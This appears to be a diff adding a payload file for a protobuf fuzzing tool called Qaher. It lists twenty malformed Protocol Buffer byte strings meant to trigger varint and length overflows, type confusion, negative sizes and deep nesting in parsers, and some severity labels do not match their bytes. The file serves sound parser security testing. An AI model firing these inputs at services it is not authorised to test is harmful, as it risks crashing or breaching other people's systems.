@@ -1,0 +1,40 @@
+# ======================================================
+# Protobuf Fuzzing - Protocol Buffer Security Testing
+# Description: Varint overflow, string overflow, field type confusion, negative sizes, nested depth, default values
+# Count: 20 payloads
+# Usage: qaher -target URL -payload payloads/protobuf.txt -type protobuf
+# Author: Qaher (قاهر) - Al-Wahsh-Lab | Palestine
+# ======================================================
+# Format: payload|type|field|severity
+
+# ========== Varint Overflow (3) ==========
+\x08\xff\xff\xff\xff\x0f|varint|large_positive|high
+\x08\xff\xff\xff\xff\xff\xff\xff\xff\xff\x01|varint|max_varint|high
+\x08\x00|varint|zero_value|medium
+
+# ========== String Overflow (3) ==========
+\x12\xff\xff\xff\xff\x0fAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA|string|length_overflow|critical
+\x12\xff\xff\xff\xff\x7fAAAA|string|huge_length|critical
+\x12\x00|string|empty_string|medium
+
+# ========== Field Type Confusion (4) ==========
+\x08\x00\x10\x00\x18\x00\x20\x00\x28\x00\x30\x00\x38\x00\x40\x00\x48\x00\x50\x00\x58\x00\x60\x00\x68\x00\x70\x00\x78\x00\x80\x01\x00|type_confusion|all_wire_types|high
+\x08\x41\x41\x41\x41|type_confusion|varint_as_string|high
+\x12\x02\x41\x41|type_confusion|string_as_varint|medium
+\x0a\x02\x08\x01|type_confusion|nested_type|high
+
+# ========== Negative Sizes (3) ==========
+\x12\xff\xff\xff\xff\x0f\x00|negative_size|underflow|critical
+\x0a\xff\xff\xff\xff\x0f\x08\x00|negative_size|nested_underflow|critical
+\x12\x02\xff\xff|negative_size|two_byte|high
+
+# ========== Nested Depth (3) ==========
+\x0a\x02\x0a\x02\x0a\x02\x0a\x02\x0a\x02|nested_depth|five_levels|high
+\x0a\x02\x0a\x02\x0a\x02\x0a\x02\x0a\x02\x0a\x02\x0a\x02\x0a\x02\x0a\x02\x0a\x02\x0a\x02|nested_depth|ten_levels|high
+\x0a\x04\x0a\x02\x0a\x02|nested_depth|three_levels|medium
+
+# ========== Default Values (4) ==========
+\x08\x00\x10\x00|default|two_zeros|medium
+\x08\x01\x10\x01|default|two_ones|medium
+\x08\x7f|default|max_signed|medium
+\x08\x80\x80\x80\x80\x00|default|min_signed|medium
